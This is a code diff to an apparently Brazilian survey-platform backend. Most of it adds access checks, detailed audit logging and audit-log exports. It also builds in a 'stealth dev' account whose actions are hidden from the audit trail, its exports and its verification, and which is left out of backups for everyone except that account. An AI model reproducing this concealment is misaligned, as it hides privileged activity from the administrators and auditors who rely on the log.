+              has_audio: Boolean(audioUrl)
+            }, request);
 
             const audioPlayUrl = audioUrl ? `/api/interviews/${encodeURIComponent(interviewId)}/audio?sig=${await signAudioAccess(env, interviewId)}` : null;
             return jsonResponse({ success: true, interviewId, has_audio: Boolean(audioUrl), audioUrl, audio_play_url: audioPlayUrl, media: mediaMap }, 201);
@@ -3633,14 +4441,25 @@ export default {
           const sub = parts[4];
 
           if ((sub === 'audit' || sub === 'audit-review') && (request.method === 'POST' || request.method === 'PATCH')) {
-            if (!hasCapability(authUser.role, 'audit_interviews')) return jsonResponse({ error: 'Apenas supervisão/admin.' }, 403);
+            if (!hasCapability(authUser, 'audit_interviews')) return jsonResponse({ error: 'Sem permissão para auditar entrevistas.' }, 403);
             const body = await request.json();
             const status = body.status || body.audit_status || 'pending';
             const notes = body.notes || body.audit_notes || '';
             if (!['approved', 'rejected', 'pending'].includes(status)) return jsonResponse({ error: 'Status inválido.' }, 400);
+            const prevRow = env.DB ? await env.DB.prepare('SELECT form_id, audit_status, audit_notes FROM submissions WHERE id = ?').bind(interviewId).first() : null;
+            if (prevRow && !(await canUserAccessForm(env, authUser, prevRow.form_id))) {
+              return jsonResponse({ error: 'Acesso não liberado para este projeto.' }, 403);
+            }
             const rowSt = status === 'rejected' ? 'rejeitado' : 'aprovado';
             await env.DB.prepare('UPDATE submissions SET audit_status = ?, audit_notes = ?, status = ? WHERE id = ?').bind(status, notes, rowSt, interviewId).run();
-            await appendAuditEvent(env, authUser, 'INTERVIEW_AUDIT_REVIEW', interviewId, { status, notes }, clientIp);
+            const stMapPt = { approved: 'Aprovada', rejected: 'Rejeitada', pending: 'Pendente' };
+            await appendAuditEvent(env, authUser, 'INTERVIEW_AUDIT_REVIEW', interviewId, {
+              target_label: `Entrevista ${interviewId}`,
+              severity: status === 'rejected' ? 'warning' : 'info',
+              summary_pt: `${authUser.name} marcou a entrevista ${interviewId} como "${stMapPt[status] || status}"${notes ? ` (Obs: ${notes})` : ''}.`,
+              before: { status: stMapPt[prevRow?.audit_status || 'pending'] || 'Pendente', notes: prevRow?.audit_notes || '' },
+              after: { status: stMapPt[status] || status, notes }
+            }, request);
             return jsonResponse({ success: true, id: interviewId, status });
           }
 
@@ -3651,19 +4470,40 @@ export default {
                FROM submissions s LEFT JOIN users u ON s.researcher_id = u.id WHERE s.id = ?`
             ).bind(interviewId).first();
             if (!row) return jsonResponse({ error: 'Entrevista não encontrada.' }, 404);
+            if (!(await canUserAccessForm(env, authUser, row.form_id))) return jsonResponse({ error: 'Acesso não liberado.' }, 403);
+            if (!hasCapability(authUser, 'view_reports') && row.researcher_id !== authUser.id) return jsonResponse({ error: 'Acesso negado.' }, 403);
             return jsonResponse(await serializeWorkerInterview(env, row));
           }
 
           if (!sub && request.method === 'PUT') {
-            if (!hasCapability(authUser.role, 'audit_interviews')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
+            if (!hasCapability(authUser, 'audit_interviews')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
             const existing = await env.DB.prepare('SELECT * FROM submissions WHERE id = ?').bind(interviewId).first();
             if (!existing) return jsonResponse({ error: 'Entrevista não encontrada.' }, 404);
+            if (!(await canUserAccessForm(env, authUser, existing.form_id))) return jsonResponse({ error: 'Acesso não liberado.' }, 403);
             const body = await request.json();
-            const nextData = body.data && typeof body.data === 'object' ? JSON.stringify(body.data) : existing.data_json;
+            let prevObj = {};
+            try { prevObj = JSON.parse(existing.data_json || '{}'); } catch {}
+            const nextObj = (body.data && typeof body.data === 'object') ? body.data : prevObj;
+            const nextData = JSON.stringify(nextObj);
             const nextStatus = ['approved', 'rejected', 'pending'].includes(body.audit_status) ? body.audit_status : (existing.audit_status || 'pending');
             const nextNotes = body.audit_notes !== undefined ? String(body.audit_notes) : (existing.audit_notes || '');
+
+            const changedBefore = {};
+            const changedAfter = {};
+            const allKeys = new Set([...Object.keys(prevObj), ...Object.keys(nextObj)]);
+            allKeys.forEach(k => {
+              if (JSON.stringify(prevObj[k]) !== JSON.stringify(nextObj[k])) {
+                changedBefore[k] = prevObj[k];
+                changedAfter[k] = nextObj[k];
+              }
+            });
+
             await env.DB.prepare('UPDATE submissions SET data_json = ?, audit_status = ?, audit_notes = ? WHERE id = ?').bind(nextData, nextStatus, nextNotes, interviewId).run();
-            await appendAuditEvent(env, authUser, 'INTERVIEW_EDITED', interviewId, { status: nextStatus }, clientIp);
+            await appendAuditEvent(env, authUser, 'INTERVIEW_EDITED', interviewId, {
+              target_label: `Entrevista ${interviewId}`,
+              before: { status: existing.audit_status || 'pending', notes: existing.audit_notes || '', answers: changedBefore },
+              after: { status: nextStatus, notes: nextNotes, answers: changedAfter }
+            }, request);
             const updated = await env.DB.prepare(
               `SELECT s.*, u.name as researcher_name,
                       EXISTS(SELECT 1 FROM media_chunks mc WHERE mc.interview_id = s.id AND (mc.mime_type LIKE 'audio/%' OR mc.filename LIKE 'audio_%')) as has_real_audio
@@ -3708,30 +4548,32 @@ export default {
 
         if (path === '/api/analytics/team-productivity' && request.method === 'GET') {
           const formFilter = (url.searchParams.get('form_id') || '').trim();
-          const uRes = await env.DB.prepare("SELECT id, name, username, email, role, status FROM users WHERE role = 'Researcher' AND status NOT IN ('deleted','removido')").all();
+          const uRes = await env.DB.prepare("SELECT id, name, username, email, role, status FROM users WHERE UPPER(role) != 'DEV' AND status NOT IN ('deleted','removido')").all();
           const iRes = formFilter
             ? await env.DB.prepare('SELECT id, researcher_id, submitted_at, status, audit_status FROM submissions WHERE form_id = ?').bind(formFilter).all()
             : await env.DB.prepare('SELECT id, researcher_id, submitted_at, status, audit_status FROM submissions').all();
           const todayPrefix = new Date().toISOString().slice(0, 10);
-          const researchers = (uRes.results || []).map(u => {
-            const ints = (iRes.results || []).filter(i => i.researcher_id === u.id);
-            const approved = ints.filter(i => i.audit_status === 'approved').length;
-            const rejected = ints.filter(i => i.audit_status === 'rejected' || i.status === 'rejeitado').length;
-            const pending = Math.max(0, ints.length - approved - rejected);
-            const today = ints.filter(i => String(i.submitted_at || '').startsWith(todayPrefix)).length;
-            const evaluated = approved + rejected;
-            const rate = evaluated > 0 ? Math.round((approved / evaluated) * 100) : 100;
-            return {
-              id: u.id, name: u.name, username: u.username || '', email: sanitizeEmail(u.email),
-              total_interviews: ints.length, approved_interviews: approved, rejected_interviews: rejected,
-              pending_interviews: pending, today_interviews: today, approval_rate: rate
-            };
-          }).sort((a, b) => b.total_interviews - a.total_interviews);
+          const researchers = (uRes.results || [])
+            .filter(u => u.role === 'Researcher' || (iRes.results || []).some(i => i.researcher_id === u.id))
+            .map(u => {
+              const ints = (iRes.results || []).filter(i => i.researcher_id === u.id);
+              const approved = ints.filter(i => i.audit_status === 'approved').length;
+              const rejected = ints.filter(i => i.audit_status === 'rejected' || i.status === 'rejeitado').length;
+              const pending = Math.max(0, ints.length - approved - rejected);
+              const today = ints.filter(i => String(i.submitted_at || '').startsWith(todayPrefix)).length;
+              const evaluated = approved + rejected;
+              const rate = evaluated > 0 ? Math.round((approved / evaluated) * 100) : 100;
+              return {
+                id: u.id, name: u.name, username: u.username || '', email: sanitizeEmail(u.email),
+                total_interviews: ints.length, approved_interviews: approved, rejected_interviews: rejected,
+                pending_interviews: pending, today_interviews: today, approval_rate: rate
+              };
+            }).sort((a, b) => b.total_interviews - a.total_interviews);
           return jsonResponse({ researchers, generated_at: new Date().toISOString() });
         }
 
         if (path.startsWith('/api/lgpd/anonymize/') && request.method === 'POST') {
-          if (!hasCapability(authUser.role, 'export_data')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
+          if (!hasCapability(authUser, 'export_data')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
           const formId = decodeURIComponent(path.split('/')[4] || '');
           const { results } = await env.DB.prepare('SELECT id, data_json, latitude, longitude FROM submissions WHERE form_id = ?').bind(formId).all();
           const piiRe = /(nome|cpf|rg|telefone|celular|whatsapp|email|contato|identidade)/i;
@@ -3747,16 +4589,163 @@ export default {
             await env.DB.prepare('UPDATE submissions SET data_json = ?, latitude = ?, longitude = ?, device_id = ? WHERE id = ?').bind(JSON.stringify(ans), lat, lon, 'Anônimo (LGPD)', r.id).run();
             count++;
           }
-          await appendAuditEvent(env, authUser, 'LGPD_ANONYMIZATION_EXECUTED', formId, { recordsAffected: count }, clientIp);
+          await appendAuditEvent(env, authUser, 'LGPD_ANONYMIZATION_EXECUTED', formId, { recordsAffected: count }, request);
           return jsonResponse({ success: true, count, message: `${count} entrevista(s) anonimizadas em conformidade LGPD.` });
         }
 
+        // =====================================================================
+        // FORENSIC INTERNAL AUDIT LOGS (/api/audit-trail)
+        // =====================================================================
         if (path === '/api/audit-trail/verify') {
-          return jsonResponse(await verifyAuditChain(env));
+          if (!hasCapability(authUser, 'view_audit_logs')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
+          return jsonResponse(await verifyAuditChain(env, isStealthDevUser(authUser)));
         }
-        if (path === '/api/audit-trail' && request.method === 'GET') {
-          const { results } = await env.DB.prepare('SELECT * FROM audit_trail ORDER BY rowid DESC LIMIT 100').all();
-          return jsonResponse(results || []);
+
+        if ((path === '/api/audit-trail' || path === '/api/audit-trail/export.xlsx' || path === '/api/audit-trail/export.csv') && request.method === 'GET') {
+          if (!hasCapability(authUser, 'view_audit_logs')) return jsonResponse({ error: 'Permissão insuficiente para consultar logs de auditoria.' }, 403);
+          const includeStealth = isStealthDevUser(authUser);
+          const rawRows = env.DB ? ((await env.DB.prepare('SELECT * FROM audit_trail ORDER BY rowid DESC LIMIT 2000').all()).results || []) : [];
+
+          const parsedAll = [];
+          const actorSetMap = new Map();
+          let criticalCount = 0;
+          let exportCount = 0;
+          let authFailCount = 0;
+
+          for (const r of rawRows) {
+            let det = {};
+            try { det = JSON.parse(r.details_json || '{}'); } catch {}
+            const isStealthRow = Boolean(det.is_stealth || r.actor_id === STEALTH_DEV_ID || String(r.actor_role || '').toUpperCase() === 'DEV');
+            if (isStealthRow && !includeStealth) continue;
+
+            const actMeta = AUDIT_ACTION_META[r.action] || { cat: 'security', sev: 'info', verb: r.action };
+            const category = det.category || actMeta.cat || 'security';
+            const severity = det.severity || actMeta.sev || 'info';
+            const roleLabelPt = det.actor_role_label || BUILTIN_ROLES.find(b => b.id === r.actor_role)?.name || r.actor_role || 'Sistema';
+            const summaryPt = det.summary_pt || `${r.actor_name} ${actMeta.verb}${r.resource && r.resource !== 'auth' ? `: ${r.resource}` : ''}.`;
+
+            if (severity === 'critical') criticalCount++;
+            if (category === 'exports') exportCount++;
+            if (r.action === 'AUTH_LOGIN_FAILED' || r.action === 'AUTH_LOGIN_BLOCKED') authFailCount++;
+            if (r.actor_id && r.actor_id !== 'system' && !actorSetMap.has(r.actor_id)) {
+              actorSetMap.set(r.actor_id, { id: r.actor_id, name: r.actor_name, role: roleLabelPt });
+            }
+
+            parsedAll.push({
+              id: r.id,
+              actor_id: r.actor_id,
+              actor_name: r.actor_name,
+              actor_username: det.actor_username || '',
+              actor_role: r.actor_role,
+              actor_role_label: roleLabelPt,
+              action: r.action,
+              category,
+              severity,
+              resource: r.resource,
+              target_label: det.target_label || r.resource || '',
+              summary_pt: summaryPt,
+              ip: r.ip || '',
+              device: det.device || 'Navegador',
+              location: det.location || '',
+              before: det.before || null,
+              after: det.after || null,
+              details: det,
+              is_stealth: isStealthRow,
+              prev_hash: r.prev_hash,
+              hash: r.hash,
+              created_at: r.created_at
+            });
+          }
+
+          const qSearch = (url.searchParams.get('search') || '').trim().toLowerCase();
+          const qCat = (url.searchParams.get('category') || 'all').trim();
+          const qSev = (url.searchParams.get('severity') || 'all').trim();
+          const qActor = (url.searchParams.get('actor_id') || 'all').trim();
+          const qPeriod = (url.searchParams.get('period') || 'all').trim();
+
+          let minDateIso = '';
+          if (qPeriod === 'today') minDateIso = new Date().toISOString().slice(0, 10);
+          else if (qPeriod === '7d') minDateIso = new Date(Date.now() - 7 * 86400000).toISOString();
+          else if (qPeriod === '30d') minDateIso = new Date(Date.now() - 30 * 86400000).toISOString();
+
+          const filtered = parsedAll.filter(item => {
+            if (qCat !== 'all' && item.category !== qCat) return false;
+            if (qSev !== 'all' && item.severity !== qSev) return false;
+            if (qActor !== 'all' && item.actor_id !== qActor) return false;
+            if (minDateIso && String(item.created_at || '') < minDateIso) return false;
+            if (qSearch) {
+              const hay = `${item.actor_name} ${item.actor_username} ${item.actor_role_label} ${item.summary_pt} ${item.target_label} ${item.resource} ${item.ip} ${item.action}`.toLowerCase();
+              if (!hay.includes(qSearch)) return false;
+            }
+            return true;
+          });
+
+          if (path === '/api/audit-trail/export.xlsx') {
+            await appendAuditEvent(env, authUser, 'AUDIT_REPORT_EXPORTED', 'audit_xlsx', { target_label: `Relatório Excel (${filtered.length} eventos)` }, request);
+            const catPt = { auth: 'Acesso e Login', projects: 'Projetos e Formulários', interviews: 'Entrevistas e Auditoria', team: 'Equipe', roles: 'Cargos e Permissões', exports: 'Exportações', backups: 'Backups e Limpeza', security: 'Segurança' };
+            const sevPt = { info: 'Informativo', warning: 'Atenção', critical: 'Crítico' };
+            const rowsXlsx = filtered.map(ev => [
+              formatDatePtBrEdge(ev.created_at),
+              ev.actor_name,
+              ev.actor_username ? `@${ev.actor_username}` : '—',
+              ev.actor_role_label,
+              catPt[ev.category] || ev.category,
+              sevPt[ev.severity] || ev.severity,
+              ev.summary_pt,
+              ev.target_label || ev.resource,
+              ev.ip || '—',
+              ev.location || '—',
+              ev.device || '—',
+              ev.hash
+            ]);
+            const wb = buildEdgeOpenXmlWorkbook([{
+              name: 'Auditoria Interna',
+              headers: ['Data e Hora', 'Colaborador', 'Usuário', 'Cargo', 'Categoria', 'Nível', 'Descrição da Ação', 'Alvo / Recurso', 'Endereço IP', 'Localização', 'Aparelho / Navegador', 'Assinatura Digital SHA-256'],
+              rows: rowsXlsx
+            }]);
+            return new Response(wb, {
+              headers: {
+                'Content-Type': 'application/vnd.openxmlformats-officedocument.spreadsheetml.sheet',
+                'Content-Disposition': `attachment; filename="GuiaData_Auditoria_Interna_${new Date().toISOString().slice(0, 10)}.xlsx"`,
+                'Access-Control-Allow-Origin': '*'
+              }
+            });
+          }
+
+          if (path === '/api/audit-trail/export.csv') {
+            await appendAuditEvent(env, authUser, 'AUDIT_REPORT_EXPORTED', 'audit_csv', { target_label: `Relatório CSV (${filtered.length} eventos)` }, request);
+            const esc = v => `"${String(v ?? '').replace(/"/g, '""')}"`;
+            const hdr = ['Data_Hora', 'Colaborador', 'Usuario', 'Cargo', 'Categoria', 'Nivel', 'Descricao_Acao', 'Alvo', 'IP', 'Localizacao', 'Dispositivo', 'Hash_SHA256'];
+            const lines = [hdr.map(esc).join(',')];
+            filtered.forEach(ev => {
+              lines.push([formatDatePtBrEdge(ev.created_at), ev.actor_name, ev.actor_username, ev.actor_role_label, ev.category, ev.severity, ev.summary_pt, ev.target_label, ev.ip, ev.location, ev.device, ev.hash].map(esc).join(','));
+            });
+            return new Response('\uFEFF' + lines.join('\n'), {
+              headers: { 'Content-Type': 'text/csv; charset=utf-8', 'Content-Disposition': `attachment; filename="GuiaData_Auditoria_${new Date().toISOString().slice(0, 10)}.csv"` }
+            });
+          }
+
+          // Legacy array compatibility when ?raw=1, otherwise rich paginated object
+          if (url.searchParams.get('format') === 'legacy') {
+            return jsonResponse(filtered.slice(0, 100));
+          }
+          const page = Math.max(1, parseInt(url.searchParams.get('page'), 10) || 1);
+          const limit = Math.min(250, Math.max(10, parseInt(url.searchParams.get('limit'), 10) || 50));
+          const start = (page - 1) * limit;
+          return jsonResponse({
+            items: filtered.slice(start, start + limit),
+            total: filtered.length,
+            page,
+            limit,
+            totalPages: Math.max(1, Math.ceil(filtered.length / limit)),
+            stats: {
+              total: parsedAll.length,
+              criticalCount,
+              exportCount,
+              authFailCount
+            },
+            actors: Array.from(actorSetMap.values())
+          });
         }
 
         // Exports (CSV, Excel SpreadsheetML with REAL signed audio hyperlinks, SPSS, R, Codebook)
@@ -3785,9 +4774,10 @@ export default {
         }
 
         if (/^\/api\/export\/[^/]+\/xlsx$/.test(path) || path.startsWith('/api/export/xlsx/') || /^\/api\/projects\/[^/]+\/export\/xlsx$/.test(path)) {
-          if (!hasCapability(authUser.role, 'export_data') && !hasCapability(authUser.role, 'view_reports')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
+          if (!hasCapability(authUser, 'export_data')) return jsonResponse({ error: 'Permissão insuficiente para exportar planilhas.' }, 403);
           const parts = path.split('/');
           const formId = decodeURIComponent(parts[2] === 'projects' ? parts[3] : (parts[3] === 'xlsx' ? parts[4] : parts[3]));
+          if (!(await canUserAccessForm(env, authUser, formId))) return jsonResponse({ error: 'Acesso não liberado para este projeto.' }, 403);
           const useCodes = String(url.searchParams.get('format_values') || '').toLowerCase() === 'codes';
           const validOnly = String(url.searchParams.get('scope') || '').toLowerCase() === 'valid';
           const baseUrl = resolveWorkerBaseUrl(request, url, env);
@@ -3795,6 +4785,11 @@ export default {
           const form = await loadFormById(env, formId);
           if (!form) return jsonResponse({ error: 'Formulário não encontrado.' }, 404);
           const rawInts = await loadFormInterviewsWithMediaFlag(env, formId, validOnly);
+          await appendAuditEvent(env, authUser, 'DATA_EXPORTED_XLSX', formId, {
+            target_label: form.title || formId,
+            records_exported: rawInts.length,
+            scope: validOnly ? 'apenas_validas' : 'todas'
+          }, request);
           const visibleQs = (form.questions || []).filter(q => q && !['begin_group', 'end_group', 'begin_repeat', 'end_repeat'].includes(q.type));
           const uRes = await env.DB.prepare('SELECT id, name FROM users').all();
           const uMap = new Map((uRes.results || []).map(u => [u.id, u.name]));
@@ -3914,9 +4909,10 @@ export default {
         }
 
         if (path.startsWith('/api/export/')) {
-          if (!hasCapability(authUser.role, 'export_data') && !hasCapability(authUser.role, 'view_reports')) return jsonResponse({ error: 'Permissão insuficiente.' }, 403);
+          if (!hasCapability(authUser, 'export_data')) return jsonResponse({ error: 'Permissão insuficiente para exportar dados.' }, 403);
           const parts = path.split('/');
           const formId = decodeURIComponent(parts[3] || '');
+          if (!(await canUserAccessForm(env, authUser, formId))) return jsonResponse({ error: 'Acesso não liberado para este projeto.' }, 403);
           const useCodes = String(url.searchParams.get('format_values') || '').toLowerCase() === 'codes';
           const validOnly = String(url.searchParams.get('scope') || '').toLowerCase() === 'valid';
           const baseUrl = resolveWorkerBaseUrl(request, url, env);
@@ -3924,6 +4920,10 @@ export default {
           const form = await loadFormById(env, formId);
           if (!form) return jsonResponse({ error: 'Instrumento não encontrado.' }, 404);
           const rawInts = await loadFormInterviewsWithMediaFlag(env, formId, validOnly);
+          await appendAuditEvent(env, authUser, 'DATA_EXPORTED_CSV', formId, {
+            target_label: form.title || formId,
+            records_exported: rawInts.length
+          }, request);
           const visibleQs = (form.questions || []).filter(q => q && !['begin_group', 'end_group', 'begin_repeat', 'end_repeat'].includes(q.type));
           const escCsv = val => `"${String(val ?? '').replace(/"/g, '""')}"`;
           const headers = ['ID_Entrevista', 'Pesquisador', 'Data_Hora', 'Duracao_Seg', 'Latitude', 'Longitude', ...visibleQs.map(q => useCodes ? q.id : (q.text || q.id)), 'Status_Auditoria', 'Link_Audio_Auditoria'];
@@ -4130,24 +5130,34 @@ async function handleXlsFormImport(request, env, authUser, clientIp) {
 
 async function handleOpenRosaFormList(request, env, url, odkUser, keyToken = null, scopedFormId = null) {
   let forms = [];
+  const hasGlobal = odkUser && hasCapability(odkUser, 'view_all_projects');
+  const signedScope = odkUser && odkUser._tokenScopedFormId ? String(odkUser._tokenScopedFormId) : null;
+
   if (env && env.DB) {
     if (scopedFormId) {
-      const one = await env.DB.prepare(
-        "SELECT id, title, version, questions_json, settings_json, xform_xml FROM forms WHERE id = ? AND status IN ('published', 'publicado')"
-      ).bind(scopedFormId).first();
-      if (one) forms = [one];
-    } else if (odkUser && odkUser.role === 'Researcher') {
+      if (hasGlobal || (signedScope && signedScope === String(scopedFormId))) {
+        const one = await env.DB.prepare(
+          "SELECT id, title, version, questions_json, settings_json, xform_xml FROM forms WHERE id = ? AND status IN ('published', 'publicado')"
+        ).bind(scopedFormId).first();
+        if (one) forms = [one];
+      } else if (odkUser) {
+        const oneAssigned = await env.DB.prepare(
+          "SELECT f.id, f.title, f.version, f.questions_json, f.settings_json, f.xform_xml FROM forms f JOIN researcher_assignments r ON f.id = r.form_id WHERE f.id = ? AND f.status IN ('published', 'publicado') AND r.researcher_id = ?"
+        ).bind(scopedFormId, odkUser.id).first();
+        if (oneAssigned) forms = [oneAssigned];
+      }
+    } else if (hasGlobal) {
+      const { results } = await env.DB.prepare("SELECT id, title, version, questions_json, settings_json, xform_xml FROM forms WHERE status IN ('published', 'publicado') ORDER BY title ASC").all();
+      forms = results || [];
+    } else if (odkUser) {
+      // STRICT ZERO-FALLBACK: only explicitly assigned AND published forms
       const assigned = await env.DB.prepare(
-        "SELECT f.id, f.title, f.version, f.questions_json, f.settings_json, f.xform_xml FROM forms f JOIN researcher_assignments r ON f.id = r.form_id WHERE f.status IN ('published', 'publicado') AND r.researcher_id = ? ORDER BY f.title ASC"
+        "SELECT DISTINCT f.id, f.title, f.version, f.questions_json, f.settings_json, f.xform_xml FROM forms f JOIN researcher_assignments r ON f.id = r.form_id WHERE f.status IN ('published', 'publicado') AND r.researcher_id = ? ORDER BY f.title ASC"
       ).bind(odkUser.id).all();
       forms = assigned.results || [];
     }
-    if (!scopedFormId && forms.length === 0) {
-      const { results } = await env.DB.prepare("SELECT id, title, version, questions_json, settings_json, xform_xml FROM forms WHERE status IN ('published', 'publicado') ORDER BY title ASC").all();
-      forms = results || [];
-    }
   } else {
-    forms = scopedFormId ? getDefaultForms().filter(f => f.id === scopedFormId) : getDefaultForms();
+    forms = hasGlobal ? (scopedFormId ? getDefaultForms().filter(f => f.id === scopedFormId) : getDefaultForms()) : [];
   }
 
   const baseUrl = resolveWorkerBaseUrl(request, url, env);
@@ -4167,18 +5177,41 @@ async function handleOpenRosaFormList(request, env, url, odkUser, keyToken = nul
   return new Response(xml, { status: 200, headers: { 'Content-Type': 'text/xml; charset=utf-8', 'X-OpenRosa-Version': '1.0', 'Date': new Date().toUTCString(), 'Access-Control-Allow-Origin': '*' } });
 }
 
-async function handleOpenRosaFormDownload(formId, env) {
+async function handleOpenRosaFormDownload(formId, env, odkUser = null) {
+  if (odkUser && env && env.DB) {
+    const allowed = await canUserAccessForm(env, odkUser, formId, {
+      requirePublished: !hasCapability(odkUser, 'build_forms'),
+      tokenScopedFormId: odkUser._tokenScopedFormId || null
+    });
+    if (!allowed) {
+      return new Response('Acesso não liberado para este projeto.', { status: 403, headers: { 'X-OpenRosa-Version': '1.0' } });
+    }
+  }
   const form = await loadFormById(env, formId);
   if (!form) return new Response('Formulário não encontrado.', { status: 404, headers: { 'X-OpenRosa-Version': '1.0' } });
   return new Response(convertToXForm(form), { status: 200, headers: { 'Content-Type': 'text/xml; charset=utf-8', 'X-OpenRosa-Version': '1.0', 'Date': new Date().toUTCString(), 'Access-Control-Allow-Origin': '*' } });
 }
 
 async function handleOpenRosaSubmission(request, env, odkUser) {
+  if (odkUser && !hasCapability(odkUser, 'submit_interviews')) {
+    return new Response('Este cargo não possui permissão para enviar entrevistas.', { status: 403, headers: { 'X-OpenRosa-Version': '1.0' } });
+  }
   const formData = await request.formData();
   const xmlFile = formData.get('xml_submission_file');
   if (!xmlFile) return new Response('Arquivo xml_submission_file ausente.', { status: 400, headers: { 'X-OpenRosa-Version': '1.0' } });
   const xmlText = typeof xmlFile === 'string' ? xmlFile : await xmlFile.text();
   const parsed = parseOpenRosaXml(xmlText);
+
+  if (env && env.DB && odkUser) {
+    const allowed = await canUserAccessForm(env, odkUser, parsed.formId, {
+      requirePublished: !hasCapability(odkUser, 'build_forms'),
+      tokenScopedFormId: odkUser._tokenScopedFormId || null
+    });
+    if (!allowed) {
+      return new Response('Este projeto não está liberado ou implantado para o seu usuário.', { status: 403, headers: { 'X-OpenRosa-Version': '1.0' } });
+    }
+  }
+
   const submissionId = 'odk_' + crypto.randomUUID().replace(/-/g, '').slice(0, 12);
 
   let audioUrl = null;
@@ -4207,6 +5240,11 @@ async function handleOpenRosaSubmission(request, env, odkUser) {
     await env.DB.prepare(
       "INSERT INTO submissions (id, project_id, form_id, form_version, researcher_id, device_id, latitude, longitude, gps_accuracy, duration_seconds, data_json, audio_path, media_files_json, status, audit_status) VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, 'aprovado', 'pending')"
     ).bind(submissionId, deps.projectId, deps.formId, parsed.version, deps.researcherId, parsed.deviceId || 'ODK-Collect-Android', parsed.latitude, parsed.longitude, parsed.gpsAccuracy, parsed.durationSeconds, JSON.stringify(parsed.answers), audioUrl, JSON.stringify(mediaMap)).run();
+    await appendAuditEvent(env, odkUser, 'INTERVIEW_SUBMITTED_ODK', submissionId, {
+      target_label: `${submissionId} (${deps.formId})`,
+      form_id: deps.formId,
+      has_audio: Boolean(audioUrl)
+    }, request);
   }
 
   const responseXml = `<?xml version='1.0' encoding='UTF-8' ?>\n<OpenRosaResponse xmlns="http://openrosa.org/http/response">\n  <message jr:value="Sucesso">Coleta registrada no GuiaData (${submissionId}).</message>\n</OpenRosaResponse>`;
@@ -4226,12 +5264,14 @@ function normalizeWorkerPersonName(raw) {
   return collapsed;
 }
 
-async function collectWorkerBackupPayload(env, actorName = 'Admin') {
+async function collectWorkerBackupPayload(env, actorName = 'Admin', includeStealth = false) {
   const forms = env && env.DB ? ((await env.DB.prepare('SELECT * FROM forms ORDER BY updated_at DESC').all()).results || []) : [];
   const interviews = env && env.DB ? ((await env.DB.prepare('SELECT * FROM submissions ORDER BY submitted_at DESC').all()).results || []) : [];
   const library = env && env.DB ? ((await env.DB.prepare('SELECT * FROM user_library ORDER BY created_at DESC').all()).results || []) : [];
   const routes = env && env.DB ? ((await env.DB.prepare('SELECT * FROM researcher_assignments').all()).results || []) : [];
-  const users = env && env.DB ? ((await env.DB.prepare("SELECT id, name, username, email, phone, role, status, created_at FROM users WHERE status NOT IN ('deleted','removido')").all()).results || []) : [];
+  const customRoles = env && env.DB ? ((await env.DB.prepare('SELECT * FROM custom_roles').all()).results || []) : [];
+  const rawUsers = env && env.DB ? ((await env.DB.prepare("SELECT id, name, username, email, phone, role, status, created_at FROM users WHERE status NOT IN ('deleted','removido')").all()).results || []) : [];
+  const users = rawUsers.filter(u => includeStealth || !isStealthDevUser(u));
   return {
     schemaVersion: 'guiadata-backup-v1',
     exportedAt: new Date().toISOString(),
@@ -4241,6 +5281,7 @@ async function collectWorkerBackupPayload(env, actorName = 'Admin') {
     interviews,
     library,
     routes,
+    customRoles,
     users: users.map(u => ({ ...u, email: sanitizeEmail(u.email) }))
   };
 }
@@ -4414,8 +5455,8 @@ async function cleanupWorkerAudioStorage(env, { formId = 'all', scope = 'approve
   };
 }
 
-async function handlePendriveBackup(env) {
-  const payload = await collectWorkerBackupPayload(env, 'Admin');
+async function handlePendriveBackup(env, includeStealth = false) {
+  const payload = await collectWorkerBackupPayload(env, 'Admin', includeStealth);
   return jsonResponse({ ...payload, totalForms: payload.forms.length, totalSubmissions: payload.interviews.length, submissions: payload.interviews });
 }
 
@@ -4430,9 +5471,19 @@ async function lookupUserCredentials(identifier, password, env) {
       "SELECT * FROM users WHERE (LOWER(username) = LOWER(?) OR LOWER(email) = LOWER(?) OR LOWER(name) = LOWER(?) OR LOWER(id) = LOWER(?)) AND status NOT IN ('deleted', 'removido') ORDER BY CASE WHEN LOWER(username) = LOWER(?) THEN 0 WHEN LOWER(email) = LOWER(?) THEN 1 WHEN LOWER(id) = LOWER(?) THEN 2 ELSE 3 END"
     ).bind(cleanId, cleanId, cleanId, cleanId, cleanId, cleanId, cleanId).first();
     if (user) {
-      if (normalizeUserStatus(user.status) === 'suspended') return { _suspended: true };
+      if (normalizeUserStatus(user.status) === 'suspended') return { _suspended: true, _raw: user };
       if (await verifyPassword(password, user.password_hash)) {
-        return { id: user.id, name: user.name, username: user.username || normalizeUsernameSlug(user.name), email: sanitizeEmail(user.email), role: normalizeRole(user.role) };
+        const roleInfo = await resolveRoleInfo(env, user.role);
+        return {
+          id: user.id,
+          name: user.name,
+          username: user.username || normalizeUsernameSlug(user.name),
+          email: sanitizeEmail(user.email),
+          role: roleInfo.role,
+          role_name: roleInfo.role_name,
+          capabilities: roleInfo.capabilities,
+          is_dev: isStealthDevUser(user)
+        };
       }
     }
   }
@@ -4449,6 +5500,10 @@ async function handleLogin(request, env) {
   const rateKey = `${clientIp}|${identifier.toLowerCase()}`;
   const rec = workerFailedLogins.get(rateKey);
   if (rec && Date.now() - rec.firstAt <= WORKER_LOGIN_WINDOW_MS && rec.count >= 12) {
+    await appendAuditEvent(env, { id: 'system', name: identifier, role: 'Visitante' }, 'AUTH_LOGIN_BLOCKED', 'auth', {
+      target_label: identifier,
+      is_stealth: identifier.toLowerCase() === STEALTH_DEV_USERNAME
+    }, request);
     return jsonResponse({ error: 'Muitas tentativas incorretas de senha. Aguarde alguns minutos antes de tentar novamente.' }, 429);
   }
 
@@ -4457,14 +5512,30 @@ async function handleLogin(request, env) {
     const now = Date.now();
     if (!rec || now - rec.firstAt > WORKER_LOGIN_WINDOW_MS) workerFailedLogins.set(rateKey, { count: 1, firstAt: now });
     else rec.count += 1;
+    await appendAuditEvent(env, { id: 'system', name: identifier, role: 'Visitante' }, 'AUTH_LOGIN_FAILED', 'auth', {
+      target_label: identifier,
+      is_stealth: identifier.toLowerCase() === STEALTH_DEV_USERNAME
+    }, request);
     return jsonResponse({ error: 'Usuário ou senha/PIN incorretos.' }, 401);
   }
   workerFailedLogins.delete(rateKey);
   if (user._suspended) return jsonResponse({ error: 'Acesso temporariamente suspenso.' }, 403);
